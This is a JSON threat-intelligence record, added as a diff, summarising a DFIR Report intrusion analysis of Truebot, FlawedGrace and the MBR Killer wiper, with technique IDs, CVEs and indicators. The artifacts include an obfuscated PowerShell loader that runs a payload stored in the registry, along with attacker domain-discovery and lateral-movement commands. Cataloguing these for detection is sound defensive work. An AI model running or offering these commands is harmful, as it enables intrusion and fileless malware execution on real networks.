@@ -1,0 +1,183 @@
+{
+ "id": "2023-06-12-dfir-report-a-truly-graceful-wipe-out",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "A Truly Graceful Wipe Out",
+ "url": "https://thedfirreport.com/2023/06/12/a-truly-graceful-wipe-out/",
+ "published": "2023-06-12",
+ "summary": "In this intrusion, dated May 2023, we observed Truebot being used to deploy Cobalt Strike and FlawedGrace (aka GraceWire & BARBWIRE) resulting in the exfiltration of data and the deployment of the MBR Killer wiper. The threat actors deployed the wiper within 29 hours of initial access. Services Private Threat Briefs: Over 25 private reports annually, […]",
+ "techniques": [
+  "T1055",
+  "T1561.002",
+  "T1048",
+  "T1036.005",
+  "T1562.001",
+  "T1140",
+  "T1027.011",
+  "T1027.010",
+  "T1053.005",
+  "T1059.001",
+  "T1204.002",
+  "T1071.001",
+  "T1094",
+  "T1033",
+  "T1069.002",
+  "T1069.001",
+  "T1482",
+  "T1057",
+  "T1087.002",
+  "T1083",
+  "T1018",
+  "T1518.001",
+  "T1012",
+  "T1021.002",
+  "T1074.001",
+  "T1003.001",
+  "T1550.002",
+  "T1078",
+  "T1543.003",
+  "T1003.002",
+  "T1566.002"
+ ],
+ "cves": [
+  "CVE-2023-34362",
+  "CVE-2021-35211"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe",
+   "section": "Cobalt Strike"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c \"&{(-join('246A3D277B38443831363736432D374636332D384638312D363736452D3636364236433637383138447D273B285B546578742E456E636F64696E675D3A3A555446382E476574537472696E6728286770202827686B6C6D3A5C736F6674776172655C325C636C7369645C272B246A2B275C747970656C69622729292E246A29297C2E28282D6A6F696E2828246572726F722E746F737472696E672829295B2831342A31292C28342F31292C5B696E745D28313636352F31363531295D29292E7265706C616365282779272C2778272929'-split'(..)'|?{$_}|%{ [char] [convert]::ToUInt32($_,16)}))|.((-join(($error.tostring())[(14/1),(4*1),$true])).replace('y','x'))}\"",
+   "program": "powershell.exe",
+   "section": "FlawedGrace"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\Classes\\CLSID\\{8D81676C-7F63-8F81-676E-666B6C67818D}\\TypeLib",
+   "section": "FlawedGrace"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_LOCAL_MACHINE\\SYSTEM\\ControlSet001\\Services\\Spooler\\RequiredPrivileges",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /C > C:\\ProgramData\\1.txt 2>&1 reg query HKEY_USERS\\\\<SID>\\Network",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C powershell Get-MpComputerStatus > C:\\Windows\\Temp\\KMzFGwGn.tmp 2>&1",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C AdFind.exe -f \"&(objectcategory=computer)\"",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C AdFind.exe -f \"objectcategory=person\"",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Controllers\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"Remote Desktop Users\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup Administrators",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user <user> /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "tasklist /S <IP of remote host>",
+   "program": "tasklist.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C wmic /node:<remote host> process get executablepath",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\chrome.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\[0-9a-f]{32}.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%Temp%\\ns[a-zA-Z0-9]{5}.tmp\\System.dll",
+   "section": "Impact"
+  }
+ ]
+}
